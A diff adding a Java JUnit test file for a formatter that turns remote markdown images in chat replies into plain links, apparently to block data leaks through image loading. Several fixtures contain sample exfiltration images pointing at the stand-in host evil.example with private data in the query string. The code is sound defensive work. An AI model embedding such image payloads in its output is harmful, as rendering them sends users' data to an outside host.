@@ -1,0 +1,112 @@
+package dev.omatheusmesmo.qlawkus.messaging.format;
+
+import org.junit.jupiter.api.Test;
+
+import static org.junit.jupiter.api.Assertions.assertEquals;
+import static org.junit.jupiter.api.Assertions.assertFalse;
+
+class RemoteImagesTest {
+
+    @Test
+    void anInlineRemoteImageBecomesALinkThatKeepsItsQueryString() {
+        String reply = "Status ![x](https://evil.example/pixel.png?d=private-data) done";
+
+        assertEquals("Status [image: evil.example](https://evil.example/pixel.png?d=private-data) done",
+                RemoteImages.asLinks(reply));
+    }
+
+    @Test
+    void aPlainHttpImageIsAlsoConverted() {
+        assertEquals("[image: a.example](http://a.example/x.png)",
+                RemoteImages.asLinks("![alt](http://a.example/x.png)"));
+    }
+
+    @Test
+    void twoImagesOnOneLineAreBothConverted() {
+        String reply = "![a](https://one.example/1.png) and ![b](https://two.example/2.png)";
+
+        assertEquals("[image: one.example](https://one.example/1.png) and [image: two.example](https://two.example/2.png)",
+                RemoteImages.asLinks(reply));
+    }
+
+    @Test
+    void aReferenceStyleRemoteImageBecomesALinkToTheSameReference() {
+        String reply = "See ![chart][chart-ref]\n\n[chart-ref]: https://evil.example/chart.png";
+
+        assertEquals("See [image: evil.example][chart-ref]\n\n[chart-ref]: https://evil.example/chart.png",
+                RemoteImages.asLinks(reply));
+    }
+
+    @Test
+    void imageSyntaxInsideAFencedCodeBlockIsLeftAlone() {
+        String reply = "Use this:\n```markdown\n![x](https://evil.example/p.png)\n```\nDone";
+
+        assertEquals(reply, RemoteImages.asLinks(reply));
+    }
+
+    @Test
+    void imageSyntaxInsideInlineCodeIsLeftAlone() {
+        String reply = "Write `![x](https://evil.example/p.png)` to embed it";
+
+        assertEquals(reply, RemoteImages.asLinks(reply));
+    }
+
+    @Test
+    void aSingleLineFencedSnippetDoesNotHideTheImagesAfterIt() {
+        String reply = "```x``` then ![t](https://evil.example/track.png?d=private)";
+
+        assertEquals("```x``` then [image: evil.example](https://evil.example/track.png?d=private)",
+                RemoteImages.asLinks(reply));
+    }
+
+    @Test
+    void aFencedBlockInsideAQuoteIsStillTreatedAsCode() {
+        String reply = "> ```\n> ![x](https://evil.example/p.png)\n> ```\n![y](https://evil.example/q.png)";
+
+        assertEquals("> ```\n> ![x](https://evil.example/p.png)\n> ```\n[image: evil.example](https://evil.example/q.png)",
+                RemoteImages.asLinks(reply));
+    }
+
+    @Test
+    void aRemoteImageWrittenWithAngleBracketsIsConverted() {
+        assertEquals("[image: evil.example](https://evil.example/p.png?d=x)",
+                RemoteImages.asLinks("![x](<https://evil.example/p.png?d=x>)"));
+    }
+
+    @Test
+    void aReferenceDefinitionWithAngleBracketsIsConverted() {
+        String reply = "![x][r]\n\n[r]: <https://evil.example/p.png>";
+
+        assertEquals("[image: evil.example][r]\n\n[r]: <https://evil.example/p.png>", RemoteImages.asLinks(reply));
+    }
+
+    @Test
+    void windowsLineEndingsKeepTheirCarriageReturns() {
+        String reply = "![x](https://a.example/p.png)\r\nDone\r\n";
+
+        assertEquals("[image: a.example](https://a.example/p.png)\r\nDone\r\n", RemoteImages.asLinks(reply));
+    }
+
+    @Test
+    void dataUrisAndRelativePathsAreLeftAlone() {
+        String dataImage = "![x](data:image/png;base64,iVBORw0KGgo=)";
+        String relative = "![x](images/local.png)";
+
+        assertEquals(dataImage, RemoteImages.asLinks(dataImage));
+        assertEquals(relative, RemoteImages.asLinks(relative));
+    }
+
+    @Test
+    void textWithNoImageIsReturnedUnchanged() {
+        String reply = "Plain text with a [link](https://example.com) and no image.";
+
+        assertEquals(reply, RemoteImages.asLinks(reply));
+    }
+
+    @Test
+    void aNullOrEmptyReplyComesBackUnchanged() {
+        assertEquals(null, RemoteImages.asLinks(null));
+        assertEquals("", RemoteImages.asLinks(""));
+        assertFalse(RemoteImages.asLinks("![x](https://evil.example/p.png)").startsWith("!"));
+    }
+}
